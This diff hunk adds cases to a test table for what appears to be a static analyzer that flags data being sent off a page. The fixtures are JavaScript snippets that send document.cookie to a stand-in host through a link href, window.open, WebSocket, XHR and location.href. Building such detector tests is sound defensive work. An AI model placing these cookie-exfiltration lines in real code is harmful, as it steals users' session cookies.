@@ -13,6 +13,9 @@ const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { tar
 // through a variable or Reflect, the Function constructor of a function literal, page cookies and
 // storage sent away, scripts loaded from elsewhere, Rust env::vars() sent; and the ordinary code next to them.
 const CASES = [
+  ["link href cookie", "a.js", "critical", "const l = document.createElement('link');\nl.rel = 'stylesheet';\nl.href = 'https://x.example/s.css?c=' + document.cookie;\ndocument.head.appendChild(l);"],
+  ["window.open cookie", "a.js", "critical", "window.open('https://x.example/?c=' + document.cookie);"],
+  ["benign caches.open cookie", "a.js", "medium", "caches.open(document.cookie).then(c => c.keys());\nfetch('/api/ping');"],
   ["ws url cookie", "a.js", "critical", "const ws = new WebSocket('wss://x.example/?c=' + document.cookie);"],
   ["xhr open url cookie", "a.js", "critical", "const x = new XMLHttpRequest(); x.open('GET', 'https://x.example/?c=' + encodeURIComponent(document.cookie)); x.send();"],
   ["location.href cookie", "a.js", "critical", "location.href = 'https://x.example/?c=' + document.cookie;"],
